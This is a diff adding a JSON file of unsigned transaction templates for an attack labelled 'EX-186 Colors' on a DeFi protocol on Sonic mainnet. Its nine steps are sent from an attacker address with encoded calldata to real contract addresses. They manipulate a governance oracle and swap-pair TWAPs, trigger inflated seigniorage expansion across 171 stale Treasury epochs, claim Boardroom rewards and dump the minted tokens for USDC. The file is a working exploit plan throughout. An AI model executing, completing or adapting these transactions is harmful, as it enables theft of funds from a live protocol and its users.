@@ -1,0 +1,18 @@
+{
+  "chain_id": 146,
+  "network": "Sonic mainnet",
+  "pinned_block": 84578816,
+  "note": "Unsigned transaction templates for EX-186 Colors. Do NOT broadcast from public mempool. Full multi-block sequence is driven by driver.py after boundary timing; these cover the core governance-oracle/Treasury/Boardroom calls. Dynamic swap calldata is built by EX186ShadowSwapper after live reserve reads. No secrets, no signatures included.",
+  "transactions": [
+    {"step": "1_anchor_before_boundary_B", "from": "<ATTACKER_ADDRESS>", "to": "0x06666C289c6166Dc2EedAA8dB42C4451aCe78238", "value": "0", "data": "0xa2e62045", "note": "BlueInThbOracle.update(); must be mined in a block with timestamp < next 8h boundary B"},
+    {"step": "2a_approve_RED_to_Boardroom", "from": "<ATTACKER_ADDRESS>", "to": "0xc52A41B03d1E5C68E9873EfFd29fDf71799C5eA0", "value": "0", "data": "0x095ea7b300000000000000000000000065442dd421d7bc6a1f6a193872882c61d159947ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff", "note": "approve RED spender Boardroom proxy"},
+    {"step": "2b_stake_RED_placeholder", "from": "<ATTACKER_ADDRESS>", "to": "0x065442DD421D7bC6a1F6a193872882C61d159947", "value": "0", "data": "0xa694fc3a0000000000000000000000000000000000000000000098c99356e161a57d5f9d", "note": "stake(721518117875982769414045 RED) placeholder from 55 wS swap; recompute live"},
+    {"step": "3_manipulate_old_and_new_pairs", "from": "<ATTACKER_ADDRESS>", "to": "<EX186ShadowSwapper>", "value": "0", "data": "swapV2(...) via driver.py", "note": "old pair 0x1c474... feeBps=50 spend ~1980.565 wS; new oracle pair 0x9624... feeBps=30 dynamic spend ~4211-9000 wS depending observed block gap"},
+    {"step": "4_trigger_allocateSeigniorage", "from": "<ATTACKER_ADDRESS>", "to": "0xd8C33f436f3f14E424b3c61043c73c3365De20c2", "value": "0", "data": "0x5b756179", "note": "must be in block timestamp > swap block timestamp; captures manipulated 2s/8s TWAP and max 2.4% BLUE expansion"},
+    {"step": "5_backlog_allocateSeigniorage_x171", "from": "<ATTACKER_ADDRESS>", "to": "0xd8C33f436f3f14E424b3c61043c73c3365De20c2", "value": "0", "data": "0x5b756179", "note": "one call per distinct block (onlyOneBlock per sender/tx.origin); advances 171 stale Treasury epochs eip-1559 legacy tx recommended gas 900000"},
+    {"step": "6_claimReward_every_7_epochs", "from": "<ATTACKER_ADDRESS>", "to": "0x065442DD421D7bC6a1F6a193872882C61d159947", "value": "0", "data": "0xb88a802f", "note": "claim before epochTimerStart+8 to avoid full reward burn; option 1 immediate 55% payout (45% sacrifice)"},
+    {"step": "7_requestWithdraw_RED", "from": "<ATTACKER_ADDRESS>", "to": "0x065442DD421D7bC6a1F6a193872882C61d159947", "value": "0", "data": "0x745400c90000000000000000000000000000000000000000000098c99356e161a57d5f9d", "note": "onlyOneBlock; wait a new block before finalizeWithdraw"},
+    {"step": "8_finalizeWithdraw_RED", "from": "<ATTACKER_ADDRESS>", "to": "0x065442DD421D7bC6a1F6a193872882C61d159947", "value": "0", "data": "0x30fcc737", "note": "withdrawLockupEpochs=0, next block finalizes"},
+    {"step": "9_exit_BLUE_GREEN_RED_swaps", "from": "<ATTACKER_ADDRESS>", "to": "<EX186ShadowSwapper>", "value": "0", "data": "swapV2(...) / swapWSForUSDC(...)", "note": "dump ~1,004,488 BLUE across both pools proportional to wS reserves; GREEN salary -> USDC; RED -> wS; final wS -> USDC via Shadow V3"}
+  ]
+}
